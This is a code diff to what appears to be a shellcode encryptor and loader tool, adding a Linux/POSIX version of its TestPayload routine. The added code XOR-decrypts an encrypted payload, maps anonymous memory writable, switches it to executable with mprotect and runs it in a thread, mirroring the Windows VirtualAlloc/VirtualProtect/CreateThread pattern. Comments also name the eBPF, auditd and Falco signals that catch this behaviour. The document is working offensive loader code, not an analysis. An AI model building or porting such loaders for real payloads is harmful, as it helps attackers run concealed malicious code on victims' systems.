@@ -4,8 +4,13 @@
 #include "include/banners.h"
 #include "include/io.h"
 
+#ifdef _WIN32
 #include <io.h>
 #include <fcntl.h>
+#else
+#include <sys/mman.h>
+#include <pthread.h>
+#endif
 
 /* Size of a boolean option flag, including NUL (e.g. "-ps"). */
 #define OPTIONAL_ARGUMENT_SIZE (SIZE_T)4
@@ -70,6 +75,7 @@ PBYTE DecryptKey(BYTE HintByte, PBYTE EncryptedKey, SIZE_T KeySize) {
     Decrypt key + shellcode and execute locally to validate the payload works.
     Returns TRUE only if the shellcode thread was created and joined.
 */
+#ifdef _WIN32
 BOOL TestPayload(PBYTE EncryptedShellcode, PBYTE EncryptedKey, SIZE_T PayloadSize, SIZE_T KeySize, BYTE HintByte) {
     HANDLE hThread = NULL;
     PBYTE  DecryptedKey = NULL;
@@ -110,6 +116,52 @@ BOOL TestPayload(PBYTE EncryptedShellcode, PBYTE EncryptedKey, SIZE_T PayloadSiz
     info("Shellcode completed execution in style!");
     return TRUE;
 }
+#else   /* ---- POSIX ---- */
+BOOL TestPayload(PBYTE EncryptedShellcode, PBYTE EncryptedKey, SIZE_T PayloadSize, SIZE_T KeySize, BYTE HintByte) {
+    PBYTE DecryptedKey = NULL;
+
+    info("Testing payload."); info("Decrypting Key");
+    if (!(DecryptedKey = DecryptKey(HintByte, EncryptedKey, KeySize))) {
+        error("Failed to decrypt key."); return FALSE;
+    }
+    info("Key decrypted sucessfully. Decrypting payload.");
+    Xor(EncryptedShellcode, PayloadSize, DecryptedKey, KeySize);
+    free(DecryptedKey);
+
+    /* Allocate a private anonymous region and apply W^X: map RW, never RWX.
+     * This mirrors the Windows VirtualAlloc(RW) -> VirtualProtect(RX) pattern. */
+    PVOID pExec = mmap(NULL, PayloadSize, PROT_READ | PROT_WRITE,
+                       MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (pExec == MAP_FAILED) { apierror("mmap"); return FALSE; }
+    memcpy(pExec, EncryptedShellcode, PayloadSize);
+
+    /* RW -> RX: executable but no longer writable. An mprotect(PROT_EXEC) on a
+     * private, file-less mapping is exactly the behavioral signal eBPF/auditd
+     * (and Falco's "anon mmap made executable" rules) watch for -- encrypting
+     * the file on disk never hid this. Same lesson as the Windows RX flip. */
+    if (mprotect(pExec, PayloadSize, PROT_READ | PROT_EXEC) != 0) {
+        apierror("mprotect"); munmap(pExec, PayloadSize); return FALSE;
+    }
+
+    info("Decrypted payload. Executing payload in local thread.");
+    pthread_t Thread;
+    /* Start the thread directly in the payload (cast through void*), matching
+     * CreateThread(..., pExec, ...). Linux shellcode must return cleanly (ret)
+     * for pthread_join to come back -- same constraint as the Windows path. */
+    int rc = pthread_create(&Thread, NULL, (void* (*)(void*))(void*)pExec, NULL);
+    if (rc != 0) {
+        errno = rc; apierror("pthread_create");
+        munmap(pExec, PayloadSize); return FALSE;
+    }
+    info("Created thread. Waiting for it to finish...");
+    fflush(stdout);                             /* keep output if the payload crashes */
+
+    pthread_join(Thread, NULL);
+    munmap(pExec, PayloadSize);
+    info("Shellcode completed execution in style!");
+    return TRUE;
+}
+#endif
 
 /*
     Parse optional flags (argv[FIRST_OPTION_ARG..]) and set the matching option
@@ -157,6 +209,7 @@ static BOOL ParseKeySize(const CHAR* Arg, SIZE_T* OutKeySize) {
 }
 
 int main(int argc, char* argv[]) {
+#ifdef _WIN32
     SetConsoleOutputCP(CP_UTF8);                 /* render the banner's box-drawing/Ø glyphs */
 
     /* When stdout is redirected (file/pipe), text mode makes the CRT scan every
@@ -166,6 +219,7 @@ int main(int argc, char* argv[]) {
     if (!GetConsoleMode(GetStdHandle(STD_OUTPUT_HANDLE), &ConsoleMode)) {
         _setmode(_fileno(stdout), _O_BINARY);
     }
+#endif                                           /* POSIX: no codepage, no CRLF/binary split */
     setvbuf(stdout, NULL, _IOFBF, 1 << 20);      /* one big buffer for multi-MB hex dumps */
     fprintf(stderr, "%s", Banner);               /* diagnostics/banner -> stderr */
 
